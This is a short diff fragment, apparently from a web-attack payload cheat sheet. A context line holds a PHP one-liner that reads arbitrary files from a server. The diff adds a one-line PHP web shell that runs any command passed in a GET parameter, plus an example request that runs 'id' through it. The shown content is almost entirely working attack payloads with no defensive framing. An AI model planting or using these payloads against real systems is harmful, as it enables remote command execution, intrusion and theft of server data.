@@ -9,3 +9,11 @@ Read arbitrary files from the server's filesystem:
 ```
 <?php echo file_get_contents('/path/to/target/file'); ?>
 ```
+Versatile Web Shell:
+```
+<?php echo system($_GET['command']); ?>
+```
+Pass an arbitrary system command via a query parameter as follows:
+```
+GET /example/exploit.php?command=id HTTP/1.1
+```
